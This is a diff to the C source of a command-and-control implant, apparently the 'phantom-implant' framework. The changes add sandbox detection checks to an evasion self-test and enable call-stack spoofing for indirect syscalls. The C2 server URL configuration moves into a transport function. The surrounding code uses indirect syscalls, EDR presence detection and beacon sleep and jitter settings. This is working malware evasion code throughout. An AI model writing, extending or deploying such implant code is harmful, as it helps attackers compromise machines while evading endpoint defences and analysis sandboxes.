@@ -17,6 +17,7 @@
 #include "evasion.h"
 #include "edr.h"
 #include "callstack.h"
+#include "sandbox.h"
 #include <stdio.h>
 #include <stdlib.h>
 
@@ -31,13 +32,6 @@ static const DWORD g_dwServerPubKeyDerLen = 294;
 // =============================================
 // CONFIGURATION — Edit these before building
 // =============================================
-#ifndef C2_SERVER_URL
-#define C2_SERVER_URL   "https://YOUR_C2_DOMAIN"
-#endif
-// Optional extra failover endpoints (comma-separated) appended after C2_SERVER_URL
-#ifndef C2_FALLBACK_URLS
-#define C2_FALLBACK_URLS ""
-#endif
 #define C2_SLEEP_MS     10000
 #define C2_JITTER_PCT   20
 #define C2_KILL_DATE    ""
@@ -53,8 +47,7 @@ __attribute__((used)) static const char g_ImplantBuildID[] = "phantom-implant " 
 // =============================================
 static VOID BuildConfig(PIMPLANT_CONFIG pConfig) {
     memset(pConfig, 0, sizeof(IMPLANT_CONFIG));
-    snprintf(pConfig->szServerURL, sizeof(pConfig->szServerURL), "%s%s%s",
-             C2_SERVER_URL, C2_FALLBACK_URLS[0] ? "," : "", C2_FALLBACK_URLS);
+    TransportSetServerURL(pConfig);
     pConfig->dwSleepMs = C2_SLEEP_MS;
     pConfig->dwJitterPct = C2_JITTER_PCT;
     memcpy(pConfig->bServerPubKey, g_ServerPubKeyDer, g_dwServerPubKeyDerLen);
@@ -124,10 +117,13 @@ static BOOL TestSyscalls(VOID) {
     printf("    [+] NtCreateThreadEx         SSN: 0x%04lX  SyscallInst: 0x%p\n",
         g_Nt.NtCreateThreadEx.dwSSn, g_Nt.NtCreateThreadEx.pSyscallInstAddress);
 
+    BOOL bSpoof = InitCallStackSpoofing();
+    printf("    [+] Call-stack spoofing: %s\n", bSpoof ? "active (call r12 gadget)" : "unavailable");
+
     PVOID pAddr = NULL; SIZE_T sSize = 4096;
     SET_SYSCALL(g_Nt.NtAllocateVirtualMemory);
     NTSTATUS s = RunSyscall((HANDLE)-1, &pAddr, (ULONG_PTR)0, &sSize, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
-    if (s == 0 && pAddr) printf("    [+] Allocated 4096 bytes at 0x%p via indirect syscall\n", pAddr);
+    if (s == 0 && pAddr) printf("    [+] Allocated 4096 bytes at 0x%p via spoofed indirect syscall\n", pAddr);
     else printf("    [-] Alloc failed: 0x%08lX\n", s);
     return TRUE;
 }
@@ -174,6 +170,8 @@ static BOOL TestEvasion(VOID) {
 
     printf("    [*] EDR presence detection...\n");
     EdrReport();
+    printf("\n[*] Sandbox checks\n");
+    SandboxReport();
     return TRUE;
 }
 
